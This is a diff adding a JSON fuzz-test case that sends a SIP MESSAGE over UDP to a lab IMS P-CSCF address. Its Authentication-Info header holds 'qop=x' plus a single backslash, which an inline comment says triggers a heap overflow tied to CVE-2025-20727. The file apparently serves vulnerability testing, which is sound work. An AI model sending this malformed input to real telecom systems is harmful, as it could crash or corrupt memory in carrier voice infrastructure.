@@ -1,0 +1,25 @@
+{
+  "type": "MESSAGE",
+  "transport": "UDP",
+  "dst_ip": "172.22.0.21",
+  "dst_port": 5060,
+  "iterations": 1,
+  "delay_ms": 200,
+  "base_params": {
+    "domain": "ims.mnc001.mcc001.3gppnetwork.org",
+    "msisdn": "222222",
+    "from_user": "111111",
+    "pcscf_host": "172.22.0.21",
+    "pcscf_port": 5060,
+    "contact_host": "172.22.0.21",
+    "contact_port": 5060
+  },
+  "fuzz_fields": {
+    "headers": {
+      "X-Probe-Id": "cve2025-20727-message",
+      "Authentication-Info": "qop=x{hex:5c}"
+    },
+    "content": "Hello World"
+  },
+  "_comment": "CVE-2025-20727: {hex:5c} = single backslash (0x5C) triggers heap overflow"
+}
